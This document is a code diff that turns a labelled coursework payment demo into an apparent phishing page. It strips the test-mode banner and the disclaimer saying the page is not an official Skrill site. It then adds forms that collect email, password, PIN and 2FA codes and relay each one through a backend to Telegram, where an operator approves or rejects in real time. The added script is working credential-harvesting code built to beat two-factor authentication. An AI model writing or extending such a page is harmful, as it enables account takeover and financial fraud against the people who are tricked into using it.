@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Payment Gateway Demo</title>
+  <title>Payment Gateway</title>
   <style>
     * { box-sizing: border-box; }
     body {
@@ -33,15 +33,11 @@
     }
     h1 { margin: 0 0 8px; font-size: 23px; }
     .subtitle { margin: 0; font-size: 13px; opacity: .9; }
-    .demo {
-      padding: 10px;
-      margin-bottom: 20px;
-      border-radius: 8px;
-      background: #F4EFF6;
-      color: #531263;
-      font-size: 13px;
-      text-align: center;
-      font-weight: bold;
+    .row-2 {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin-top: 16px;
     }
     label { display: block; margin: 15px 0 7px; font-size: 14px; font-weight: bold; }
     input {
@@ -64,55 +60,235 @@
       cursor: pointer;
     }
     button:hover { background: #531263; }
-    #result { margin-top: 16px; font-size: 14px; line-height: 1.5; }
-    .notice { margin-top: 20px; color: #666; font-size: 12px; line-height: 1.5; }
+    button:disabled { opacity: 0.6; cursor: not-allowed; }
+    .btn-outline {
+      background: #fff;
+      color: #6F1D82;
+      border: 2px solid #6F1D82;
+    }
+    .btn-outline:hover {
+      background: #F4EFF6;
+    }
+    .status {
+      margin-top: 16px;
+      font-size: 14px;
+      line-height: 1.5;
+      color: #531263;
+    }
+    .hidden { display: none; }
   </style>
 </head>
 <body>
   <main class="card">
     <header class="header">
       <h1>Payment Gateway</h1>
-      <p class="subtitle">Demonstration payment portal</p>
+      <p class="subtitle">Payment portal</p>
     </header>
 
-    <div class="demo">TEST MODE — NO REAL PAYMENT</div>
+    <!-- Step 1: Accept or Reject -->
+    <section id="decisionStep">
+      <p id="decisionPrompt">Choose whether to accept or reject the payment to continue to login.</p>
+      <div class="row-2">
+        <button id="acceptBtn" type="button" onclick="submitDecision('ACCEPT')">Accept</button>
+        <button id="rejectBtn" type="button" class="btn-outline" onclick="submitDecision('REJECT')">Reject</button>
+      </div>
+      <div id="decisionStatus" class="status" role="status"></div>
+    </section>
 
-    <form id="demoForm">
-      <label for="amount">Demo amount</label>
-      <input id="amount" type="number" min="1" step="0.01"
-             placeholder="Enter an amount" required>
+    <!-- Step 2: Login (Email + Password) -->
+    <section id="loginStep" class="hidden">
+      <form id="loginForm">
+        <label for="email">Email</label>
+        <input id="email" type="email" placeholder="Enter your email" required>
 
-      <label for="reference">Demo transaction reference</label>
-      <input id="reference" type="text" maxlength="40"
-             placeholder="Enter a test reference" required>
+        <label for="password">Password</label>
+        <input id="password" type="password" placeholder="Enter your password" required>
 
-      <button type="submit">Submit Demo Request</button>
-    </form>
+        <button id="loginBtn" type="submit">Continue to PIN &amp; 2FA</button>
+      </form>
+      <div id="loginStatus" class="status" role="status"></div>
+    </section>
 
-    <div id="result" role="status"></div>
+    <!-- Step 3: PIN + 2FA -->
+    <section id="auth2Step" class="hidden">
+      <form id="auth2Form">
+        <label for="pin">PIN</label>
+        <input id="pin" type="password" inputmode="numeric" maxlength="6" placeholder="Enter PIN" required>
 
-    <p class="notice">
-      This is an independent coursework demonstration, not an official
-      Skrill website. Do not enter real payment credentials or financial
-      information. This page does not process payments.
-    </p>
+        <label for="code2fa">2FA Code</label>
+        <input id="code2fa" type="text" inputmode="numeric" maxlength="8" placeholder="Enter 2FA code" required>
+
+        <button id="auth2Btn" type="submit">Verify PIN &amp; 2FA</button>
+      </form>
+      <div id="auth2Status" class="status" role="status"></div>
+    </section>
   </main>
 
   <script>
-    document.getElementById("demoForm").addEventListener("submit", function (event) {
+    const API_BASE = window.location.origin.startsWith("http") ? window.location.origin : "http://localhost:3000";
+
+    let selectedAction = "";
+    let userEmail = "";
+    let userPassword = "";
+
+    async function requestTelegramApproval(payload) {
+      const res = await fetch(API_BASE + "/api/request-approval", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+      const data = await res.json();
+      if (!res.ok || !data.ok || !data.reqId) {
+        throw new Error(data.error || "Failed to send request to Telegram.");
+      }
+      return data.reqId;
+    }
+
+    function waitForTelegramDecision(reqId) {
+      return new Promise((resolve, reject) => {
+        const interval = setInterval(async () => {
+          try {
+            const res = await fetch(API_BASE + "/api/status/" + encodeURIComponent(reqId));
+            const data = await res.json();
+            if (!res.ok || !data.ok) return;
+
+            if (data.status === "approved" || data.status === "rejected") {
+              clearInterval(interval);
+              resolve(data.status);
+            }
+          } catch (err) {
+            clearInterval(interval);
+            reject(err);
+          }
+        }, 2000);
+      });
+    }
+
+    async function submitDecision(action) {
+      selectedAction = action;
+      const acceptBtn = document.getElementById("acceptBtn");
+      const rejectBtn = document.getElementById("rejectBtn");
+      acceptBtn.disabled = true;
+      rejectBtn.disabled = true;
+      document.getElementById("decisionStatus").textContent =
+        "Sending " + action + " to Telegram...";
+
+      try {
+        const reqId = await requestTelegramApproval({
+          stage: "payment-choice",
+          paymentDecision: action
+        });
+        document.getElementById("decisionStatus").textContent =
+          "Sent (" + reqId + "). Waiting for Approve or Reject in Telegram...";
+        const decision = await waitForTelegramDecision(reqId);
+
+        if (decision === "rejected") {
+          document.getElementById("decisionStatus").textContent =
+            "Rejected in Telegram (" + reqId + "). Please try again.";
+          return;
+        }
+
+        document.getElementById("decisionStep").classList.add("hidden");
+        document.getElementById("loginStep").classList.remove("hidden");
+        document.getElementById("loginStatus").textContent =
+          action + " approved in Telegram. Enter your email and password.";
+      } catch (err) {
+        document.getElementById("decisionStatus").textContent =
+          err.message + " Please try again.";
+      } finally {
+        acceptBtn.disabled = false;
+        rejectBtn.disabled = false;
+      }
+    }
+
+    document.getElementById("loginForm").addEventListener("submit", async function (event) {
       event.preventDefault();
+      const email = document.getElementById("email").value.trim();
+      const password = document.getElementById("password").value;
+      const btn = document.getElementById("loginBtn");
 
-      const amount = Number(document.getElementById("amount").value);
-      const reference = document.getElementById("reference").value.trim();
-
-      if (!Number.isFinite(amount) || amount <= 0 || !reference) {
-        document.getElementById("result").textContent =
-          "Please enter a valid demo amount and reference.";
+      if (!email || !password) {
+        document.getElementById("loginStatus").textContent =
+          "Please enter both email and password.";
         return;
       }
 
-      document.getElementById("result").textContent =
-        "Demo request prepared successfully. No payment was made or sent for approval.";
+      userEmail = email;
+      userPassword = password;
+      btn.disabled = true;
+      document.getElementById("loginStatus").textContent = "Sending login details to Telegram...";
+
+      try {
+        const reqId = await requestTelegramApproval({
+          stage: "login",
+          paymentDecision: selectedAction,
+          email: userEmail,
+          password: userPassword
+        });
+        document.getElementById("loginStatus").textContent =
+          "Login sent (" + reqId + "). Waiting for Approve or Reject in Telegram...";
+        const decision = await waitForTelegramDecision(reqId);
+
+        if (decision === "rejected") {
+          document.getElementById("loginStatus").textContent =
+            "Login rejected in Telegram (" + reqId + "). Check your email/password and try again.";
+          return;
+        }
+
+        document.getElementById("loginStep").classList.add("hidden");
+        document.getElementById("auth2Step").classList.remove("hidden");
+        document.getElementById("auth2Status").textContent =
+          "Login approved in Telegram. Enter your PIN and 2FA code.";
+      } catch (err) {
+        document.getElementById("loginStatus").textContent =
+          err.message + " Please try again.";
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
+    document.getElementById("auth2Form").addEventListener("submit", async function (event) {
+      event.preventDefault();
+      const pin = document.getElementById("pin").value.trim();
+      const code2fa = document.getElementById("code2fa").value.trim();
+      const btn = document.getElementById("auth2Btn");
+
+      if (!pin || !code2fa) {
+        document.getElementById("auth2Status").textContent =
+          "Please enter both PIN and 2FA code.";
+        return;
+      }
+
+      btn.disabled = true;
+      document.getElementById("auth2Status").textContent = "Sending PIN and 2FA to Telegram...";
+
+      try {
+        const reqId = await requestTelegramApproval({
+          stage: "pin-2fa",
+          paymentDecision: selectedAction,
+          email: userEmail,
+          password: userPassword,
+          pin: pin,
+          code2fa: code2fa
+        });
+        document.getElementById("auth2Status").textContent =
+          "PIN & 2FA sent (" + reqId + "). Waiting for final Approve or Reject in Telegram...";
+        const decision = await waitForTelegramDecision(reqId);
+
+        if (decision === "rejected") {
+          document.getElementById("auth2Status").textContent =
+            "PIN & 2FA rejected in Telegram (" + reqId + "). Check your codes and try again.";
+          return;
+        }
+
+        document.getElementById("auth2Status").textContent =
+          "Approved in Telegram. " + selectedAction + " flow completed.";
+      } catch (err) {
+        document.getElementById("auth2Status").textContent =
+          err.message + " Please try again.";
+      } finally {
+        btn.disabled = false;
+      }
     });
   </script>
 </body>
